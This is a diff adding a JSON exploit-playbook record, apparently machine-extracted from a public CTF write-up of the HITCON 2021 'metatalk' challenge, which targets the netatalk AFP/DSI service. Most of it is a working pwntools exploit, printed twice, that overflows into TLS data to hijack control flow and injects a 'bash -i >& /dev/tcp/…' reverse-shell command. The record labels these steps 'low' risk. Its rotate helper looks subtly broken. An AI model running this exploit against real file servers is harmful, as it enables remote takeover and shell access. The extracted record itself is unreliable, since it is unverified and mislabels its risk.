@@ -1,0 +1,154 @@
+{
+  "id": "perfectblue-ctf-writeups-313521647b41",
+  "technique_id": "TECH-80ECEAAFF560B3E9",
+  "name": "metatalk",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "2021",
+  "difficulty": "",
+  "os": "",
+  "services": [],
+  "technologies": [],
+  "description": "bug: using this to smash adjacent pages. with crashes we figure out it's TLS data. keep fixing pointers until we get a decent crash. the primitive that we used overwrites something related to catch hook and gets RIP control during linker exception. exploit:",
+  "concept": "bug: using this to smash adjacent pages. with crashes we figure out it's TLS data. keep fixing pointers until we get a decent crash. the primitive that we used overwrites something related to catch hook and gets RIP control during linker exception. exploit:",
+  "objective": "Reproduce the documented solution for metatalk and recover the flag.",
+  "prerequisites": [],
+  "indicators": [
+    "Documented command 1",
+    "Documented command 2"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "not stated"
+  },
+  "lessons_learned": [],
+  "negative_results": [],
+  "source": {
+    "repository": "perfectblue/ctf-writeups",
+    "url": "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2021/hitcon-ctf-2021/metatalk/README.md",
+    "author": "perfectblue",
+    "license": "not stated",
+    "path": "2021/hitcon-ctf-2021/metatalk/README.md",
+    "commit": "db9b964bf35c210567ea508383e91a9c423adaee",
+    "retrieved_at": "2026-11-26T13:51:13.629390+00:00",
+    "content_sha256": "0a5aaf758bd052d9a8bbab6032a7f7a1a0721888c2434cd9ff3f34a1ffc8813b",
+    "usage_note": "Derived methodology from a public write-up; original prose remains under the source repository's terms.",
+    "playbook_sha256": "9d06e1d1ceb106aeb621e62d552c9fb76e9ee85e6a43ffc4460757a1eff5808c",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 1,
+      "passed": 1,
+      "failed": 0,
+      "skipped": 1,
+      "failures": []
+    },
+    "extractor_version": "3",
+    "format": "markdown",
+    "source_urls": [
+      "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2021/hitcon-ctf-2021/metatalk/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/perfectblue/ctf-writeups/blob/db9b964bf35c210567ea508383e91a9c423adaee/2021/hitcon-ctf-2021/metatalk/README.md"
+  ],
+  "source_repository": "perfectblue/ctf-writeups",
+  "author": "perfectblue",
+  "license": "not stated",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 1/1 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-26T13:51:13.629422+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "metatalk",
+      "buffer_overflow",
+      "2021"
+    ],
+    "services": [],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/* Receiving DSIWrite data is done in AFP function, not here */\n  if (dsi->header.dsi_data.dsi_doff) {\n      LOG(log_maxdebug, logtype_dsi, \"dsi_stream_receive: write request\");\n      dsi->cmdlen = dsi->header.dsi_data.dsi_doff;\n  }\n\n  if (dsi_stream_read(dsi, dsi->commands, dsi->cmdlen) != dsi->cmdlen)\n    return 0;",
+      "language": "cpp",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport socket\n\nconnect_pkt = \"\"\nconnect_pkt += p8(0)\nconnect_pkt += p8(4) # DSIFUNC_OPEN\nconnect_pkt += \"\\x00\" * 14\n\n#r = remote(\"localhost\",5566)\n#r = remote(\"{target_ip}\",5566)\nr = remote(\"{target_ip}\" ,\"4869\")\n\nr.recvuntil(\"Proof of Work - Give me the token of:\")\nprint(r.recvline())\nr.sendline(raw_input().rstrip())\n\nr.send(connect_pkt)\npkt = \"\"\n\nafp_data = \"\"\nafp_data += p8(0x12) # function idx = afp_login_ext\n#afp_data += p8(0)  # pad\nafp_data += p8(6) # version len, debug this maybe\nafp_data += \"AFP3.4\"\nafp_data += p8(4) # uam name len TODO\nafp_data += \"DHX2\" # TODO\n\n# 0x00000000006567a0\n\nrol = lambda val, r_bits, max_bits: \\\n    (val > (max_bits-(r_bits%max_bits)))\n\nusername_data = \"\"\nusername_data += \"root\\x00\\x00\\x00\\x00\"\nusername_data += p64(0x00000000006567a0 + 0x100) # rdx  @ a8\nusername_data += p64(0x00000000006567a0 + 0x120) # rdx\nusername_data += p64(0) # longjmp env\nusername_data += p64(rol(0x00000000006567a0+0x200,0x11,64)) # r9 +8    rorred -> rbp\nusername_data += p64(0) # r9 +0x10\nusername_data += p64(0) # r9 +0x18\nusername_data += p64(0x6567f8) # r14 +0x20\nusername_data += p64(0) # r9 +0x28\nusername_data += p64(rol(0x00000000006567a0+0x300,0x11,64)) # r8 +0x30 rorred -> rsp\nusername_data += p64(rol(0x40CFFA,0x11,64)) # rdx +0x38 rorred\n\nusername_data += \"echo \\\"bash -i >& /dev/tcp/REDACTED/6969 0>&1\\\"|bash\\x00\"\n\nafp_data += p8(len(username_data))\nafp_data += username_data\n\npkt += p8(0) # dsi_flags\npkt += p8(2) # dsi_command = DSIFUNC_CMD\npkt += p16(0x1337) # dsi_requestID\npkt += p32(socket.ntohl(0)) # dsi_off (htonl)\npkt += p32(socket.ntohl(len(afp_data))) # dsi_len\npkt += p32(0) # dsi reserved\npkt += afp_data\n\nr.send(pkt)\npause()\n\n# dsi header\nPKT_LEN = 0x109000 - 0x10\nERRNO_OFFS = 0x80\nCANARY_OFFS = 0x1022a8 - 0x10\n\npkt = \"\"\npkt += p8(0) # dsi_flags\npkt += p8(2) # dsi_command = DSIFUNC_CMD\npkt += p16(0x1337) # dsi_requestID\npkt += p32(socket.ntohl(PKT_LEN)) # dsi_off (htonl)\npkt += p32(socket.ntohl(0)) # dsi_len\npkt += p32(0) # dsi reserved\n#pkt += \"A\" * PKT_LEN\npkt2 = \"\"\n\npkt2 += \"A\" * 0x102220\npkt2 += p64(0x63F880  - 0x38)\npkt2 += p64(0x00000000006567a8) * 9\n#pkt2 += \"X\" * (0x102270 - len(pkt2))\npkt2 += p64(0x63F888  - 0x80)\npkt2 += \"B\" * (CANARY_OFFS - len(pkt2)) # padding\npkt2 += \"C\" * 8 # canary\npkt2 += \"\\x00\" * 8 # ptrguard\n\n#g = cyclic_gen(string.ascii_uppercase+string.ascii_lowercase+string.digits, n=8)\n#pkt2 += g.get(0x102270)\n#pkt2 += \"A\" * 0x102270\n#pkt2 += p64(0x63F880)\n#pkt2 += \"B\" * (0x1022a8 - len(pkt2))\n#pkt2 += p64(0x63F880 - 0x38)\n#pkt2 += p64(0x63F888 - 0x38)\n#pkt2 += p64(0x63F890 - 0x38)\n#pkt2 += \"A\" * 0x102270\n#\n#pkt2 += \"B\" * 8 \n#pkt2 += p64(0x63F880 + ERRNO_OFFS)\n#pkt2 += \"C\" * (PKT_LEN - len(pkt2))\n\npkt += pkt2\n\n#g = cyclic_gen(string.ascii_uppercase+string.ascii_lowercase+string.digits, n=8)\n#pkt += g.get(PKT_LEN)\n\npause()\n\n#r.send(connect_pkt)\n\nr.send(pkt)\n\nr.interactive()\n\"\"\"\nset follow-fork-mode child\nb dsi_stream_read\n\"\"\"\n# 0x102200 errno location (-0x10)\n\n# 0x80",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "documented-command-1",
+      "phase": "analysis",
+      "title": "Documented command 1",
+      "action": "Run the documented command 1 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "/* Receiving DSIWrite data is done in AFP function, not here */\n  if (dsi->header.dsi_data.dsi_doff) {\n      LOG(log_maxdebug, logtype_dsi, \"dsi_stream_receive: write request\");\n      dsi->cmdlen = dsi->header.dsi_data.dsi_doff;\n  }\n\n  if (dsi_stream_read(dsi, dsi->commands, dsi->cmdlen) != dsi->cmdlen)\n    return 0;",
+      "language": "cpp",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "documented-command-2",
+      "phase": "exploitation",
+      "title": "Documented command 2",
+      "action": "Run the documented command 2 and inspect its output.",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\nimport socket\n\nconnect_pkt = \"\"\nconnect_pkt += p8(0)\nconnect_pkt += p8(4) # DSIFUNC_OPEN\nconnect_pkt += \"\\x00\" * 14\n\n#r = remote(\"localhost\",5566)\n#r = remote(\"{target_ip}\",5566)\nr = remote(\"{target_ip}\" ,\"4869\")\n\nr.recvuntil(\"Proof of Work - Give me the token of:\")\nprint(r.recvline())\nr.sendline(raw_input().rstrip())\n\nr.send(connect_pkt)\npkt = \"\"\n\nafp_data = \"\"\nafp_data += p8(0x12) # function idx = afp_login_ext\n#afp_data += p8(0)  # pad\nafp_data += p8(6) # version len, debug this maybe\nafp_data += \"AFP3.4\"\nafp_data += p8(4) # uam name len TODO\nafp_data += \"DHX2\" # TODO\n\n# 0x00000000006567a0\n\nrol = lambda val, r_bits, max_bits: \\\n    (val > (max_bits-(r_bits%max_bits)))\n\nusername_data = \"\"\nusername_data += \"root\\x00\\x00\\x00\\x00\"\nusername_data += p64(0x00000000006567a0 + 0x100) # rdx  @ a8\nusername_data += p64(0x00000000006567a0 + 0x120) # rdx\nusername_data += p64(0) # longjmp env\nusername_data += p64(rol(0x00000000006567a0+0x200,0x11,64)) # r9 +8    rorred -> rbp\nusername_data += p64(0) # r9 +0x10\nusername_data += p64(0) # r9 +0x18\nusername_data += p64(0x6567f8) # r14 +0x20\nusername_data += p64(0) # r9 +0x28\nusername_data += p64(rol(0x00000000006567a0+0x300,0x11,64)) # r8 +0x30 rorred -> rsp\nusername_data += p64(rol(0x40CFFA,0x11,64)) # rdx +0x38 rorred\n\nusername_data += \"echo \\\"bash -i >& /dev/tcp/REDACTED/6969 0>&1\\\"|bash\\x00\"\n\nafp_data += p8(len(username_data))\nafp_data += username_data\n\npkt += p8(0) # dsi_flags\npkt += p8(2) # dsi_command = DSIFUNC_CMD\npkt += p16(0x1337) # dsi_requestID\npkt += p32(socket.ntohl(0)) # dsi_off (htonl)\npkt += p32(socket.ntohl(len(afp_data))) # dsi_len\npkt += p32(0) # dsi reserved\npkt += afp_data\n\nr.send(pkt)\npause()\n\n# dsi header\nPKT_LEN = 0x109000 - 0x10\nERRNO_OFFS = 0x80\nCANARY_OFFS = 0x1022a8 - 0x10\n\npkt = \"\"\npkt += p8(0) # dsi_flags\npkt += p8(2) # dsi_command = DSIFUNC_CMD\npkt += p16(0x1337) # dsi_requestID\npkt += p32(socket.ntohl(PKT_LEN)) # dsi_off (htonl)\npkt += p32(socket.ntohl(0)) # dsi_len\npkt += p32(0) # dsi reserved\n#pkt += \"A\" * PKT_LEN\npkt2 = \"\"\n\npkt2 += \"A\" * 0x102220\npkt2 += p64(0x63F880  - 0x38)\npkt2 += p64(0x00000000006567a8) * 9\n#pkt2 += \"X\" * (0x102270 - len(pkt2))\npkt2 += p64(0x63F888  - 0x80)\npkt2 += \"B\" * (CANARY_OFFS - len(pkt2)) # padding\npkt2 += \"C\" * 8 # canary\npkt2 += \"\\x00\" * 8 # ptrguard\n\n#g = cyclic_gen(string.ascii_uppercase+string.ascii_lowercase+string.digits, n=8)\n#pkt2 += g.get(0x102270)\n#pkt2 += \"A\" * 0x102270\n#pkt2 += p64(0x63F880)\n#pkt2 += \"B\" * (0x1022a8 - len(pkt2))\n#pkt2 += p64(0x63F880 - 0x38)\n#pkt2 += p64(0x63F888 - 0x38)\n#pkt2 += p64(0x63F890 - 0x38)\n#pkt2 += \"A\" * 0x102270\n#\n#pkt2 += \"B\" * 8 \n#pkt2 += p64(0x63F880 + ERRNO_OFFS)\n#pkt2 += \"C\" * (PKT_LEN - len(pkt2))\n\npkt += pkt2\n\n#g = cyclic_gen(string.ascii_uppercase+string.ascii_lowercase+string.digits, n=8)\n#pkt += g.get(PKT_LEN)\n\npause()\n\n#r.send(connect_pkt)\n\nr.send(pkt)\n\nr.interactive()\n\"\"\"\nset follow-fork-mode child\nb dsi_stream_read\n\"\"\"\n# 0x102200 errno location (-0x10)\n\n# 0x80",
+      "language": "py",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "pwntools"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-26T13:51:13.971002+00:00",
+  "updated_at": "2026-11-26T13:51:13.971016+00:00"
+}
